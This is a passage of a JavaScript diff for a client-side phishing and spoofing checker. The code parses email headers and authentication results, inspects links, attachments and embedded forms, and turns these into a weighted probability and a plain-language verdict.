+    return {name: str(A,'3707') || str(A,'3704') || str(A,'3001') || (embedded ? 'embedded message' : 'attachment'), mime: embedded ? 'message/rfc822' : (str(A,'370E') || 'application/octet-stream'), data: bin(A,'3701') || new Uint8Array(0)};
+  });
+  const b64b = u => { let t = ''; for (let i = 0; i < u.length; i += 0x8000) t += String.fromCharCode.apply(null, u.subarray(i, i + 0x8000)); return btoa(t).replace(/(.{76})/g,'$1\n'); };
+  const b64t = t => b64b(new TextEncoder().encode(t));
+  const clean = t => t.replace(/[\r\n"]/g,' ');
+  let hdr;
+  if (transport.trim()){
+    hdr = []; let skip = false;
+    for (const l of transport.replace(/\r\n?/g,'\n').replace(/\n+$/,'').split('\n')){
+      if (/^[ \t]/.test(l)){ if (!skip) hdr.push(l); continue; }
+      skip = /^(content-type|content-transfer-encoding|mime-version):/i.test(l);
+      if (!skip && l.trim()) hdr.push(l);
+    }
+  } else {
+    hdr = ['X-Email-Check-Source: msg-no-transport', 'From: ' + (fromName ? '"' + clean(fromName) + '" ' : '') + (fromAddr ? '<' + clean(fromAddr) + '>' : ''), 'Subject: ' + clean(subject)];
+  }
+  const B = 'msgpart' + Math.random().toString(36).slice(2);
+  const parts = [];
+  if (body) parts.push('Content-Type: text/plain; charset="utf-8"\nContent-Transfer-Encoding: base64\n\n' + b64t(body));
+  if (html) parts.push('Content-Type: text/html; charset="utf-8"\nContent-Transfer-Encoding: base64\n\n' + b64t(html));
+  atts.forEach(a => parts.push('Content-Type: ' + clean(a.mime).replace(/;/g,'') + '; name="' + clean(a.name) + '"\nContent-Disposition: attachment; filename="' + clean(a.name) + '"\nContent-Transfer-Encoding: base64\n\n' + b64b(a.data)));
+  const raw = hdr.join('\n') + '\nMIME-Version: 1.0\nContent-Type: multipart/mixed; boundary="' + B + '"\n\n' + parts.map(x => '--' + B + '\n' + x + '\n').join('') + '--' + B + '--\n';
+  return {raw, hasTransport: !!transport.trim(), headerText: hdr.filter(l => !/^X-Email-Check-Source/i.test(l)).join('\n'), nAtt: atts.length, fromRtf};
+}
+
+/* ---------- auth results ---------- */
+function parseAR(v){
+  const clean = v.replace(/\([^()]*\)/g,' ');
+  const segs = clean.split(';').map(s => s.trim()).filter(Boolean);
+  const r = {serv:'', methods:{}};
+  if (segs.length && !/^[a-z-]+\s*=/i.test(segs[0])) r.serv = segs.shift().replace(/^i=\d+\s*;?\s*/,'').trim();
+  else if (segs.length && /^i=\d+$/i.test(segs[0])) { segs.shift(); if (segs.length && !/^[a-z-]+\s*=/i.test(segs[0])) r.serv = segs.shift(); }
+  for (const s of segs){
+    const m = s.match(/^([a-z-]+)\s*=\s*([a-z]+)/i);
+    if (!m) continue;
+    const k = m[1].toLowerCase(); const props = {result:m[2].toLowerCase()};
+    for (const pm of s.matchAll(/([a-z]+\.[a-z-]+|reason|action)\s*=\s*"?([^\s;"]+)"?/gi)) props[pm[1].toLowerCase()] = pm[2];
+    (r.methods[k] = r.methods[k] || []).push(props);
+  }
+  return r;
+}
+
+/* ---------- link analysis ---------- */
+function unwrap(u){
+  try {
+    const x = new URL(u);
+    if (/safelinks\.protection\.outlook\.com$/i.test(x.hostname) && x.searchParams.get('url')) return {url:x.searchParams.get('url'), wrapped:'Microsoft Safe Links'};
+    if (/urldefense\.(com|proofpoint\.com)$/i.test(x.hostname)) return {url:u, wrapped:'Proofpoint'};
+  } catch {}
+  return {url:u, wrapped:''};
+}
+function hostOf(u){ try { return new URL(u).hostname.toLowerCase(); } catch { return ''; } }
+function analyseLink(href, text){
+  const {url, wrapped} = unwrap(href.trim());
+  const host = hostOf(url);
+  const flags = [];
+  if (!host) return null;
+  if (/^\d{1,3}(\.\d{1,3}){3}$/.test(host) || host.startsWith('[')) flags.push(['bad','raw IP address']);
+  if (/^[^/]*\/\/[^/]*@/.test(url)) flags.push(['bad','"@" trick in address']);
+  if (SHORTENERS.has(host)) flags.push(['warn','link shortener hides destination']);
+  if (RISKY_TLD.has(host.split('.').pop())) flags.push(['warn','.' + host.split('.').pop() + ' domain']);
+  const la = lookalike(host); if (la) la.forEach(x => flags.push([x.sev, x.msg]));
+  if (/^http:/i.test(url)) flags.push(['warn','not encrypted (http)']);
+  const shown = (text||'').trim();
+  const shownHost = (shown.match(/(?:https?:\/\/)?((?:[a-z0-9-]+\.)+[a-z]{2,})(?:[/:?#]|$)/i)||[])[1];
+  if (shownHost && orgDomain(shownHost.toLowerCase()) !== orgDomain(host)) flags.push(['bad', 'text shows ' + shownHost.toLowerCase() + ' but goes to ' + host]);
+  if (isTrusted(host) && !flags.some(f => f[0]==='bad')) flags.push(['ok','trusted domain']);
+  return {url, host, text: shown, wrapped, flags};
+}
+
+/* ---------- main analysis ---------- */
+function analyse(raw){
+  raw = raw.replace(/\r\n?/g,'\n').replace(/^\s+/,'');
+  if (!raw.trim()) return null;
+  const single = raw.trim();
+  if (!/\n/.test(single) && /@/.test(single) && !/^[A-Za-z-]+:\s/.test(single)) return analyseAddress(single);
+
+  const F = [];
+  const add = (sev, title, detail) => F.push({sev, title, detail});
+  const hasHeaders = looksLikeHeaders(raw);
+  const acc = {html:[], text:[], att:[]};
+  let h = [];
+  if (hasHeaders){ const [ht] = splitHB(raw); h = parseHeaders(ht); walk(raw, acc, 0); }
+  else acc.text.push(raw);
+
+  const from = parseAddr(hget(h,'from'));
+  const replyTo = parseAddr(hget(h,'reply-to'));
+  const retPath = parseAddr(hget(h,'return-path'));
+  const sender = parseAddr(hget(h,'sender'));
+  const subject = decodeWords(hget(h,'subject')||'');
+  const date = hget(h,'date')||'';
+  const msgid = hget(h,'message-id')||'';
+
+  /* auth */
+  const arList = hall(h,'authentication-results');
+  const arcList = hall(h,'arc-authentication-results');
+  /* Merge the topmost block of Authentication-Results stamped by the same receiver.
+     iCloud (Apple Mail) writes SPF, DKIM and DMARC as separate headers (spf.icloud.com, dkim-verifier.icloud.com, dmarc.icloud.com). */
+  let AR = null;
+  const srcList = arList.length ? arList : arcList;
+  if (srcList.length){
+    const parsed = srcList.map(parseAR), top = parsed[0];
+    const orgOf = x => (x.serv || '').split(/\s/)[0] ? orgDomain((x.serv || '').split(/\s/)[0]) : '';
+    const org = orgOf(top);
+    AR = {serv: top.serv, methods: {}};
+    const servs = [];
+    for (const x of parsed){
+      if (x !== top && (!org || orgOf(x) !== org)) break;
+      if (x.serv) servs.push(x.serv.split(/\s/)[0]);
+      for (const k in x.methods) (AR.methods[k] = AR.methods[k] || []).push(...x.methods[k]);
+    }
+    if (servs.length > 1) AR.serv = [...new Set(servs)].join(', ');
+  }
+  const arSource = arList.length ? 'Authentication-Results' : (arcList.length ? 'ARC-Authentication-Results' : '');
+  const rspf = hget(h,'received-spf');
+  const m = AR ? AR.methods : {};
+  const spf = m.spf?.[0] || (rspf ? {result:(rspf.match(/^\s*([a-z]+)/i)||[])[1]?.toLowerCase()} : null);
+  const dkims = m.dkim || [];
+  const dmarc = m.dmarc?.[0] || null;
+  const compauth = m.compauth?.[0] || null;
+  const dkimSigs = hall(h,'dkim-signature').map(v => ({d:(v.match(/\bd=([^;\s]+)/)||[])[1]||'', s:(v.match(/\bs=([^;\s]+)/)||[])[1]||''}));
+  const authAs = (hget(h,'x-ms-exchange-organization-authas')||'').toLowerCase();
+
+  const noTransport = hget(h,'x-email-check-source') === 'msg-no-transport';
+  if (noTransport) add('warn','This .msg has no internet headers','Outlook only keeps the original headers for mail received from outside. This file was sent internally, is a draft, or was saved from Sent Items, so who sent it cannot be proven. Sender and content are still checked.');
+  if (!hasHeaders) add('warn','No headers, so the sender cannot be confirmed','Only the body was pasted. Links and wording are checked, but proving who sent it needs the full headers or the .msg file.');
+  else if (!noTransport){
+    if (!from || !from.addr) add('warn','No From address found','The pasted text has headers but no readable From line.');
+    if (!AR && !rspf){
+      if (authAs === 'internal') add('info','Internal message','Microsoft 365 marked this as sent from inside your own organisation, so external authentication results are not stamped.');
+      else add('warn','No authentication results','There is no Authentication-Results header. Paste the headers of the copy you received (not a forwarded copy), so the receiving server\'s verdict is included.');
+    }
+  }
+
+  const res = (x) => x?.result || '';
+  if (spf){
+    const r = res(spf);
+    const sev = r==='pass' ? 'ok' : r==='fail' ? 'bad' : 'warn';
+    add(sev, 'SPF ' + r, `The sending server ${r==='pass'?'is':'is not'} authorised to send for ${spf['smtp.mailfrom'] || (retPath && retPath.domain) || 'the envelope domain'}.` + (r==='pass' ? ' SPF checks the hidden envelope sender, not the From line you see.' : ''));
+  }
+  if (dkims.length){
+    dkims.forEach(d => {
+      const r = res(d);
+      add(r==='pass'?'ok':r==='fail'?'bad':'warn', 'DKIM ' + r + (d['header.d'] && d['header.d'] !== 'none' ? ' for ' + d['header.d'] : ''), r==='pass' ? 'The message was cryptographically signed by this domain and not altered in transit.' : r==='none' ? 'The message was not signed.' : 'The signature did not verify. The message may have been altered or forged.');
+    });
+  } else if (AR && dkimSigs.length) add('info','DKIM signature present but not reported','Signed by ' + dkimSigs.map(x => x.d).join(', ') + '. The receiving server did not record a result.');
+  if (dmarc){
+    const r = res(dmarc);
+    const map = {pass:['ok','The From domain is authenticated and aligned. This is the strongest single sign the sender is real.'], fail:['bad','The From domain failed DMARC. Someone other than the real domain owner sent this.'], bestguesspass:['warn','The domain publishes no DMARC policy. Microsoft guessed it would have passed.'], none:['warn','The From domain publishes no DMARC policy, so spoofing it is easier.']};
+    const [sev, txt] = map[r] || ['warn','DMARC result ' + r + '.'];
+    add(sev, 'DMARC ' + r + (dmarc['header.from'] ? ' for ' + dmarc['header.from'] : ''), txt + (dmarc.action ? ' Action taken: ' + dmarc.action + '.' : ''));
+  }
+  if (compauth){
+    const r = res(compauth);
+    add(r==='pass'?'ok':r==='fail'?'bad':'warn', 'Microsoft composite authentication ' + r, 'Microsoft 365\'s overall judgement of whether the sender is who it claims' + (compauth.reason ? ' (reason ' + compauth.reason + ')' : '') + '.');
+  }
+
+  /* alignment computed locally */
+  if (from && from.org && (spf || dkims.length)){
+    const dkAligned = dkims.some(d => res(d)==='pass' && d['header.d'] && orgDomain(d['header.d']) === from.org);
+    const mf = spf?.['smtp.mailfrom'] ? orgDomain(spf['smtp.mailfrom'].split('@').pop()) : (retPath ? retPath.org : '');
+    const spAligned = res(spf)==='pass' && mf === from.org;
+    if (dkAligned || spAligned) add('ok','From domain is aligned', `${from.org} is backed by ${[dkAligned&&'a passing DKIM signature', spAligned&&'a passing SPF check'].filter(Boolean).join(' and ')} for the same domain.`);
+    else if (!dmarc || res(dmarc)!=='pass') add('bad','From domain is not backed by authentication', `Nothing that passed authentication belongs to ${from.org}. The visible sender may be forged.`);
+  }
+
+  /* sender identity */
+  if (from && from.addr){
+    const inName = (from.name.match(/[^\s<>"']+@[^\s<>"']+/)||[])[0];
+    if (inName && inName.toLowerCase() !== from.addr.toLowerCase()) add('bad','Display name shows a different address', `The name reads "${from.name}" but the real address is ${from.addr}.`);
+    if (!isTrusted(from.domain)){
+      for (const t of TRUSTED){ const b = brandOf(t); if (b && from.name.toLowerCase().includes(b)) { add('warn','Display name uses a brand it does not own', `The name mentions "${b}" but the message comes from ${from.domain}.`); break; } }
+    }
+    const la = lookalike(from.domain); if (la) la.forEach(x => add(x.sev, 'Sender domain ' + x.msg, from.domain));
+    if (FREEMAIL.has(from.org)) add('info','Sent from free webmail', from.org + ' is a personal mail service. Fine for individuals, unusual for a company, bank or government agency.');
+    if (DISPOSABLE.has(from.org)) add('bad','Disposable mailbox', from.org + ' is a throwaway address service.');
+    if (isTrusted(from.domain)) add('info','Sender domain is on your trusted list', 'Trusted only matters if the authentication checks above also pass.');
+  }
+  if (replyTo && replyTo.addr && from && replyTo.org !== from.org){
+    const sev = FREEMAIL.has(replyTo.org) && !FREEMAIL.has(from.org) ? 'bad' : 'warn';
+    add(sev,'Replies go somewhere else', `Reply-To is ${replyTo.addr}, not ${from.domain}. Common in invoice and payment scams.`);
+    const la = lookalike(replyTo.domain); if (la) la.forEach(x => add(x.sev, 'Reply-To domain ' + x.msg, replyTo.domain));
+  }
+  if (retPath && retPath.org && from && retPath.org !== from.org) add('info','Bounce address is a different domain', `Return-Path is ${retPath.domain}. Normal for bulk mail services, suspicious if combined with failed checks.`);
+  if (sender && sender.org && from && sender.org !== from.org) add('info','Sent on behalf of', `Sender header is ${sender.addr}.`);
+  const midDom = (msgid.match(/@([^>\s]+)/)||[])[1];
+  if (midDom && from && from.org && orgDomain(midDom) !== from.org && !/outlook\.com|google\.com|amazonses|sendgrid|mailgun|mail\.gmail/i.test(midDom)) add('info','Message-ID from another domain', midDom);
+
+  /* Microsoft spam verdicts */
+  const fop = hget(h,'x-forefront-antispam-report') || '';
+  const cat = (fop.match(/CAT:([A-Z]+)/)||[])[1];
+  const sfv = (fop.match(/SFV:([A-Z]+)/)||[])[1];
+  const scl = parseInt(hget(h,'x-ms-exchange-organization-scl') ?? (fop.match(/SCL:(-?\d+)/)||[])[1], 10);
+  if (cat && /PHSH|HPHSH|HPHISH|SPOOF|GIMP|UIMP|DIMP|MALW/.test(cat)) add('bad','Microsoft 365 classed it as ' + ({PHSH:'phishing',HPHSH:'high confidence phishing',HPHISH:'high confidence phishing',SPOOF:'spoofing',GIMP:'impersonation',UIMP:'user impersonation',DIMP:'domain impersonation',MALW:'malware'}[cat]||cat), 'Category ' + cat + ' in X-Forefront-Antispam-Report.');
+  else if (cat && /SPM|HSPM|BULK/.test(cat)) add('warn','Microsoft 365 classed it as ' + (cat==='BULK'?'bulk mail':'spam'), 'Category ' + cat + '.');
+  if (!isNaN(scl) && scl >= 5) add('warn','High spam confidence level','SCL ' + scl + ' (5 or more is treated as spam).');
+  else if (!isNaN(scl) && scl >= 0 && scl <= 1 && !cat?.match(/PHSH|SPOOF/)) add('info','Low spam confidence level','SCL ' + scl + (sfv ? ', filter verdict ' + sfv : '') + '.');
+
+  /* route */
+  const hops = hall(h,'received').map(v => {
+    const t = Date.parse((v.split(';').pop()||'').trim().replace(/\s+\([^)]*\)\s*$/,''));
+    return {from:(v.match(/\bfrom\s+([^\s(;]+)/i)||[])[1]||'', by:(v.match(/\bby\s+([^\s(;]+)/i)||[])[1]||'', ip:(v.match(/\[([0-9a-f.:]+)\]/i)||[])[1]||'', t: isNaN(t) ? null : t};
+  }).reverse();
+  hops.forEach((x,i) => { x.delay = (i && x.t && hops[i-1].t) ? (x.t - hops[i-1].t)/1000 : null; });
+  const dateT = Date.parse(date);
+  const firstT = hops.find(x => x.t)?.t;
+  if (!isNaN(dateT) && firstT && Math.abs(firstT - dateT) > 24*3600e3) add('warn','Date does not match delivery', 'The Date header is more than a day away from when servers first handled it. Possibly back-dated or re-sent.');
+
+  /* body */
+  const links = [], seen = new Set();
+  let forms = 0, pwd = 0, bodyText = '';
+  acc.html.forEach(html => {
+    const doc = new DOMParser().parseFromString(html, 'text/html');
+    doc.querySelectorAll('a[href]').forEach(a => {
+      const href = a.getAttribute('href');
+      if (!/^https?:/i.test(href)) return;
+      const k = href + '|' + a.textContent.trim();
+      if (seen.has(k)) return; seen.add(k);
+      const L = analyseLink(href, a.textContent); if (L) links.push(L);
+    });
+    forms += doc.querySelectorAll('form').length;
+    pwd += doc.querySelectorAll('input[type=password]').length;
+    bodyText += ' ' + (doc.body?.textContent || '');
+  });
+  acc.text.forEach(t => {
+    bodyText += ' ' + t;
+    for (const mm of t.matchAll(/https?:\/\/[^\s<>"')\]]+/gi)){
+      const u = mm[0].replace(/[.,;:!?]+$/,'');
+      if ([...seen].some(k => k.startsWith(u))) continue;
+      seen.add(u + '|'); const L = analyseLink(u, ''); if (L) links.push(L);
+    }
+  });
+  const badLinks = links.filter(l => l.flags.some(f => f[0]==='bad')).length;
+  const warnLinks = links.filter(l => !l.flags.some(f => f[0]==='bad') && l.flags.some(f => f[0]==='warn')).length;
+  if (badLinks) add('bad', badLinks + ' dangerous link' + (badLinks>1?'s':''), 'See the links table. Do not click them.');
+  if (warnLinks) add('warn', warnLinks + ' questionable link' + (warnLinks>1?'s':''), 'See the links table.');
+  if (pwd) add('bad','Embedded password form','The email itself contains a password field. Legitimate services never ask for passwords inside an email.');
+  else if (forms) add('warn','Embedded form','The email contains a form that can submit data.');
+
+  acc.att.forEach(a => {
+    const n = a.name;
+    a.sev = BAD_EXT.test(n) || /\.(pdf|docx?|xlsx?|jpg|png)\.[a-z0-9]{2,5}$/i.test(n) ? 'bad' : WARN_EXT.test(n) ? 'warn' : 'ok';
+    if (a.bytes && a.sev !== 'bad'){ const head = new TextDecoder().decode(a.bytes.slice(0,600)).toLowerCase(); if (/<html|<script|<form|<svg/.test(head)) a.sev = 'bad', a.why = 'contains web page code'; }
+  });
+  const badAtt = acc.att.filter(a => a.sev==='bad');
+  if (badAtt.length) add('bad','Risky attachment', badAtt.map(a => a.name).join(', ') + '. HTML, SVG, script, shortcut and disk image attachments are common phishing and malware carriers.');
+  else if (acc.att.some(a => a.sev==='warn')) add('warn','Attachment needs care', acc.att.filter(a => a.sev==='warn').map(a => a.name).join(', ') + '. Archives and macro-enabled files can hide malware.');
+
+  const lower = (subject + ' ' + bodyText).toLowerCase();
+  const hits = PRESSURE.filter(w => lower.includes(w));
+  if (hits.length >= 3) add('warn','Pressure or bait language', 'Found: ' + hits.join(', ') + '.');
+  else if (hits.length) add('info','Some trigger words', 'Found: ' + hits.join(', ') + '. Common in both real and fake mail.');
+
+  return {mode:'message', hasHeaders, F, from, replyTo, retPath, subject, date, msgid, AR, arSource, spf, dkims, dmarc, compauth, hops, links, att:acc.att};
+}
+
+function analyseAddress(a){
+  const F = []; const add = (sev,title,detail) => F.push({sev,title,detail});
+  const p = parseAddr(a);
+  const addr = p?.addr || a;
+  const [local, domain=''] = addr.split('@');
+  const okSyntax = /^[A-Za-z0-9.!#$%&'*+/=?^_`{|}~-]{1,64}$/.test(local||'') && !/^\.|\.\.|\.$/.test(local||'') && /^(?=.{1,253}$)([a-z0-9](?:[a-z0-9-]{0,61}[a-z0-9])?\.)+[a-z]{2,}$/i.test(domain);
+  add(okSyntax?'ok':'bad', okSyntax?'Valid address format':'Invalid address format', okSyntax?'The address is correctly formed. Whether the mailbox exists can only be confirmed by contacting the mail server, which this page deliberately does not do.':'This could not be delivered as written.');
+  const d = domain.toLowerCase(), o = orgDomain(d);
+  const la = lookalike(d); if (la) la.forEach(x => add(x.sev, 'Domain ' + x.msg, d));
+  if (isTrusted(d)) add('ok','Domain is on your trusted list', 'This only proves the domain name is right. A received email still needs its headers checked.');
+  if (FREEMAIL.has(o)) add('info','Free webmail address', o + ' is a personal mail service.');
+  if (DISPOSABLE.has(o)) add('bad','Disposable mailbox', o + ' is a throwaway address service.');
+  if (RISKY_TLD.has(d.split('.').pop())) add('warn','Unusual top-level domain', '.' + d.split('.').pop() + ' is heavily used for abuse.');
+  if (/^(admin|administrator|support|helpdesk|it|security|noreply|no-reply|billing|accounts?|payroll|hr)$/i.test(local)) add('info','Role address', 'Generic role names are often used in impersonation.');
+  if (p?.name && /@/.test(p.name)) add('bad','Display name contains another address', p.name);
+  return {mode:'address', F, addr, domain:d};
+}
+
+/* ---------- probability ---------- */
+/* Heuristic weights in log-odds. Not trained on data: a transparent estimate. */
+const WEIGHTS = [
+  [/^DMARC fail/, 3], [/^DMARC pass/, -2.5], [/^DMARC (none|bestguesspass)/, 0.6],
+  [/composite authentication fail/, 2], [/composite authentication pass/, -1], [/composite authentication softfail/, 0.8],
+  [/^SPF pass/, -0.4], [/^SPF fail/, 1.2], [/^SPF softfail/, 0.6],
+  [/^DKIM pass/, -0.5], [/^DKIM fail/, 1.2], [/^DKIM none/, 0.4],
+  [/^From domain is aligned/, -1.5], [/not backed by authentication/, 1.5],
+  [/classed it as (phishing|high confidence|spoofing|.*impersonation|malware)/, 3], [/classed it as (spam|bulk)/, 1],
+  [/Display name shows a different address/, 2.5], [/Display name uses a brand/, 1.2],
+  [/imitates the name|near-identical|characters away/, 3], [/uses the name/, 1], [/punycode|non-ASCII/, 1],
+  [/Replies go somewhere else/, 1.2], [/dangerous link/, 2], [/questionable link/, 0.6],
+  [/Embedded password form/, 3], [/Embedded form/, 1], [/Risky attachment/, 2.5], [/Attachment needs care/, 0.8],
+  [/Pressure or bait/, 0.8], [/Some trigger words/, 0.2], [/High spam confidence/, 1], [/Low spam confidence/, -0.5],
+  [/Disposable mailbox/, 2], [/Invalid address format/, 1.5], [/Date does not match/, 0.5], [/Sent from free webmail/, 0.4],
+  [/No authentication results|no internet headers|No headers/, 0.3], [/Internal message/, -1.5]
+];
+function probability(r){
+  let logit = r.mode === 'address' ? -2 : -1.2;
+  const used = [];
+  r.F.forEach(f => {
+    const hit = WEIGHTS.find(([re]) => re.test(f.title));
+    const w = hit ? hit[1] : f.sev === 'bad' ? 1.5 : f.sev === 'warn' ? 0.5 : 0;
+    if (w) { logit += w; used.push([f.title, w]); }
+  });
+  const p = 1 / (1 + Math.exp(-logit));
+  const authKnown = r.mode === 'message' && r.hasHeaders && (r.dmarc || r.spf || r.dkims?.length) && !r.F.some(f => /no internet headers/.test(f.title));
+  const conf = r.mode === 'address' ? 'low' : authKnown ? 'high' : 'low';
+  return {p, conf, used: used.sort((a,b) => Math.abs(b[1]) - Math.abs(a[1]))};
+}
+const pct = p => p < 0.01 ? '<1%' : p > 0.99 ? '>99%' : Math.round(p*100) + '%';
+
+/* ---------- plain-language reasons ---------- */
+const REASONS = [
+  [/^DMARC fail/, (f,r) => `It claims to be from ${r.from?.domain || 'a domain'}, but that domain's own anti-spoofing check (DMARC) says it did not send it.`],
+  [/^DMARC pass/, (f,r) => `${r.dmarc?.['header.from'] || r.from?.domain || 'The sender'}'s own anti-spoofing check (DMARC) confirms it sent this email.`],
+  [/^DMARC (none|bestguesspass)/, (f,r) => `${r.from?.domain || 'The sending domain'} does not publish an anti-spoofing policy, so it is easier to fake.`],
+  [/composite authentication fail/, () => 'Microsoft 365 judged that the sender is faked.'],
+  [/composite authentication pass/, () => 'Microsoft 365 is satisfied the sender is who it says it is.'],
+  [/^SPF pass/, (f,r) => `The server that delivered it is approved to send mail for ${r.spf?.['smtp.mailfrom'] || 'the sending domain'}.`],
+  [/^SPF (fail|softfail)/, () => 'The server that delivered it is not on the sending domain\'s approved list.'],
+  [/^DKIM pass/, (f) => `It carries a valid digital signature${f.title.split(' for ')[1] ? ' from ' + f.title.split(' for ')[1] : ''}, so it was not altered on the way.`],
+  [/^DKIM (none|fail)/, () => 'It has no valid digital signature from the sender.'],
+  [/^From domain is aligned/, () => 'The address you see in From matches the domain that passed these checks.'],
+  [/not backed by authentication/, () => 'Nothing proves the From address is real. Anyone could have typed it in.'],
+  [/classed it as (phishing|high confidence)/, () => 'Microsoft 365\'s own filter flagged it as phishing.'],
+  [/classed it as (spoofing|.*impersonation)/, () => 'Microsoft 365\'s own filter flagged it as impersonating someone.'],
+  [/classed it as malware/, () => 'Microsoft 365\'s own filter flagged it as carrying malware.'],
+  [/classed it as (spam|bulk)/, () => 'Microsoft 365 rated it as spam or bulk mail.'],
+  [/Display name shows a different address/, (f,r) => `The sender's name pretends to be one address while the real address is ${r.from?.addr || 'different'}. This is a common disguise.`],
+  [/Display name uses a brand/, (f) => 'The sender name uses a well-known brand, but the address does not belong to that brand. ' + f.detail.replace(/^The name mentions /,'It mentions ')],
+  [/imitates the name|near-identical|characters away/, (f) => `The domain ${f.detail} is made to look like a real one: it ${f.title.replace(/^(Sender|Reply-To) domain |^Domain /,'')}.`],
+  [/uses the name/, (f) => `The domain ${f.detail} borrows a well-known name it does not own.`],
+  [/punycode|non-ASCII/, () => 'The domain uses international characters that can imitate normal letters.'],
+  [/Replies go somewhere else/, (f,r) => `If you reply, it goes to ${r.replyTo?.addr || 'a different address'}, not the sender shown.`],
+  [/dangerous link/, () => 'Links show one address but take you somewhere else, or go to a raw internet address.'],
+  [/questionable link/, () => 'Some links use shorteners, unusual domains or no encryption.'],
+  [/Embedded password form/, () => 'It has a password box inside the email itself. Real services never ask for this.'],
+  [/Embedded form/, () => 'It contains a form that can send off what you type.'],
+  [/Risky attachment/, (f) => `It has an attachment (${f.detail.split('. ')[0]}) of a type commonly used to steal passwords or install malware.`],
+  [/Attachment needs care/, () => 'It has an archive or macro-enabled attachment, which can hide malware.'],
+  [/Pressure or bait/, (f) => `It uses pressure wording to rush you (${f.detail.replace(/^Found: /,'').replace(/\.$/,'')}).`],
+  [/High spam confidence/, () => 'Microsoft\'s spam filter scored it as spam.'],
+  [/Low spam confidence/, () => 'Microsoft\'s spam filter scored it as clean.'],
+  [/Internal message/, () => 'It was sent from inside your own organisation.'],
+  [/no internet headers|No headers|No authentication results/, () => 'There are no sender authentication results, so who sent it cannot be proven.'],
+  [/Sent from free webmail/, (f,r) => `It comes from a free personal account (${r.from?.org || 'webmail'}), unusual for a business or agency.`],
+  [/Disposable mailbox/, () => 'It comes from a throwaway email service.'],
+  [/Date does not match/, () => 'The date on the email does not match when it was actually delivered.'],
+  [/Valid address format/, () => 'The address is correctly formed.'],
+  [/Invalid address format/, () => 'The address is not correctly formed.'],
+  [/trusted list/, () => 'The domain is on your trusted list.']
+];
+function plain(f, r){ const m = REASONS.find(([re]) => re.test(f.title)); try { return m ? m[1](f, r) : f.title + '.'; } catch { return f.title + '.'; } }
+function reasons(r){
+  const P = probability(r);
+  const wOf = f => { const hit = WEIGHTS.find(([re]) => re.test(f.title)); return hit ? hit[1] : f.sev === 'bad' ? 1.5 : f.sev === 'warn' ? 0.5 : f.sev === 'ok' ? -0.3 : 0; };
+  const list = r.F.map(f => ({f, w: wOf(f)})).filter(x => x.w);
+  const against = list.filter(x => x.w > 0).sort((a,b) => b.w - a.w).map(x => plain(x.f, r));
+  const forIt = list.filter(x => x.w < 0).sort((a,b) => a.w - b.w).map(x => plain(x.f, r));
+  const uniq = a => [...new Set(a)];
+  return {P, against: uniq(against), forIt: uniq(forIt)};
+}
+
+/* ---------- verdict + render ---------- */
+function verdict(r){
+  const P = probability(r);
+  const bad = r.F.filter(f => f.sev==='bad').length, warn = r.F.filter(f => f.sev==='warn').length, ok = r.F.filter(f => f.sev==='ok').length;
+  if (r.mode === 'address'){
+    if (P.p >= 0.7) return ['bad','Suspicious address','The address itself shows signs of impersonation or abuse.',bad,warn,ok];
+    if (P.p >= 0.3) return ['warn','Check this address','Nothing conclusive, but see the notes below.',bad,warn,ok];
+    return ['ok','Address looks normal','Correctly formed with no lookalike signs. A format check cannot prove a person is behind it.',bad,warn,ok];
+  }
+  const dm = r.dmarc?.result;
+  if (P.p >= 0.7 || dm === 'fail') return ['bad','Likely spoofed or phishing','Do not click links, open attachments or reply. Report it using the Report button in Outlook.',bad,warn,ok];
+  if (!r.hasHeaders) return ['unk','Sender not confirmed','Without headers this can only check content. Paste the full source to confirm who sent it.',bad,warn,ok];
+  if (P.p >= 0.3) return ['warn','Treat with caution','Some checks failed or are missing. Verify with the sender using contact details you already have.',bad,warn,ok];
+  if (P.conf === 'high') return ['ok','Likely genuine sender','Authentication passed and lines up with the visible From address. Stay alert to unusual requests.',bad,warn,ok];
+  return ['warn','Not enough evidence','Authentication could not be confirmed. Treat as unverified.',bad,warn,ok];
+}
+const ICON = {bad:'!', warn:'?', ok:'✓', info:'i'};
+const ORDER = {bad:0, warn:1, ok:2, info:3};
+function tile(label, x, extra){
+  const r = x?.result || 'not found';
+  const c = r==='pass' ? 't-ok' : r==='fail' ? 't-bad' : 't-warn';
+  return `<div class="tile ${c}"><b>${esc(label)}</b><strong>${esc(r)}</strong><small>${esc(extra||'')}</small></div>`;
+}
+function fmtDelay(s){ if (s == null) return ''; if (s < 0) return 'clock skew'; if (s < 60) return Math.round(s) + 's'; if (s < 3600) return Math.round(s/60) + 'm'; return (s/3600).toFixed(1) + 'h'; }
+let LAST = null;
+function render(r){
+  const out = $('out');
+  if (!r){ out.innerHTML = '<div class="card empty"><h2>Nothing to analyse</h2><p>Paste an email or an address first.</p></div>'; return; }
+  LAST = r;
+  const [cls, head, sub, bad, warn, ok] = verdict(r);
+  const F = [...r.F].sort((a,b) => ORDER[a.sev] - ORDER[b.sev]);
+  const P = probability(r);
+  const label = r.mode === 'address' ? 'Chance this address is used for impersonation or abuse' : 'Chance this is phishing or spoofed';
+  let html = `<div class="verdict ${cls}"><h2>${esc(head)}</h2><div class="prob"><strong>${esc(pct(P.p))}</strong><span>${esc(label)}<br><small>${P.conf === 'high' ? 'Higher confidence: based on your mail server\'s authentication results.' : 'Lower confidence: sender authentication could not be checked.'}</small></span></div><div class="meter" role="img" aria-label="${esc(pct(P.p))}"><i style="width:${Math.max(1, Math.round(P.p*100))}%"></i></div><p>${esc(sub)}</p><div class="counts"><span>${bad} red flag${bad===1?'':'s'}</span><span>${warn} warning${warn===1?'':'s'}</span><span>${ok} passed</span></div></div>`;
+
+  const R = reasons(r);
+  const bigList = cls === 'ok' ? R.forIt : R.against, smallList = cls === 'ok' ? R.against : R.forIt;
+  const whyHead = {ok:'Why it looks genuine', warn:'Why to be careful', bad:'Why it looks fake', unk:'Why it cannot be confirmed'}[cls];
+  const smallHead = cls === 'ok' ? 'Still worth noting' : 'In its favour';
+  html += `<div class="card why ${cls}"><h2>${esc(whyHead)}</h2>${bigList.length ? `<ul>${bigList.slice(0,6).map(t => `<li>${esc(t)}</li>`).join('')}</ul>` : '<p class="note">No strong signals either way.</p>'}${smallList.length ? `<h3>${esc(smallHead)}</h3><ul class="minor">${smallList.slice(0,4).map(t => `<li>${esc(t)}</li>`).join('')}</ul>` : ''}${cls === 'ok' && r.mode === 'message' ? '<p class="note">Genuine sender does not guarantee a safe request. If it asks for money, bank detail changes or sign-in details, confirm by phone using a number you already have.</p>' : ''}</div>`;
+  if (r.mode === 'message' && r.hasHeaders){
+    html += `<div class="card"><h2>Sender</h2><dl class="kv">
